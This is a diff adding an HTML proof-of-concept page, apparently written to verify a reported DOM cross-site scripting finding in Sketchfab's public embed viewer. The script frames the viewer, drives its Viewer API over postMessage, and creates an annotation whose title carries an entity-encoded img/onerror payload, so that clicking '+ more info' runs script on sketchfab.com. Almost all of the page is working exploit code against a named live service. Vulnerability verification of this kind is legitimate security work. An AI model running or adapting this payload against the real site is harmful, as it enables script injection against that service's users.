@@ -1,0 +1,35 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>Verification of finding 243</title>
+<h3>Attacker page - verifying Sketchfab embed DOM XSS (finding 243)</h3>
+<p>This page frames the public Sketchfab embed viewer and drives its Viewer API over postMessage.
+The annotation title carries an entity-encoded &lt;img onerror&gt;. If the viewer's hotspot overlay
+re-decodes DOMPurify's output, clicking "+ more info" runs alert(document.domain) on sketchfab.com.</p>
+<div id="box"></div>
+<pre id="log"></pre>
+<script>
+var S = 'https://sketchfab.com', MODEL = 'a9ce10ef6580408a80949cce1d60270b', step = 0, timer;
+var title = '&lt;img\nsrc=x:\nonerror=\n"alert(document.domain)"&gt;';
+function log(s){document.getElementById('log').textContent += s + '\n';}
+var f = document.createElement('iframe');
+f.width = 480; f.height = 420;
+f.src = S + '/models/' + MODEL + '/embed?api_version=1.12.1&api_id=vfy&autostart=1';
+document.getElementById('box').append(f);
+function send(m){f.contentWindow.postMessage(m, S);}
+function req(id, member, args){send({type:'api.request', instanceId:'vfy', requestId:id, member:member, arguments:args});}
+timer = setInterval(function(){
+  if (step === 0) send({type:'api.initialize', name:'1.12.1', requestId:'i'});
+  if (step === 1) req('c', 'createAnnotationFromScenePosition', [[0,0,0],[0,-5,2],[0,0,0], title, 'Click below for the details']);
+}, 2000);
+addEventListener('message', function(e){
+  if (e.origin !== S) return;
+  var d = e.data || {};
+  if (step === 0 && d.type === 'api.initialize.result') { step = 1; log('viewer accepted api.initialize from ' + location.origin); }
+  else if (step === 1 && d.requestId === 'c' && d.results && d.results[0] === null) {
+    step = 2; clearInterval(timer);
+    req('g', 'gotoAnnotation', [d.results[1], {preventCameraAnimation:true, preventCameraMove:true}]);
+    log('annotation created - now click "+ more info" inside the viewer');
+  }
+});
+</script>
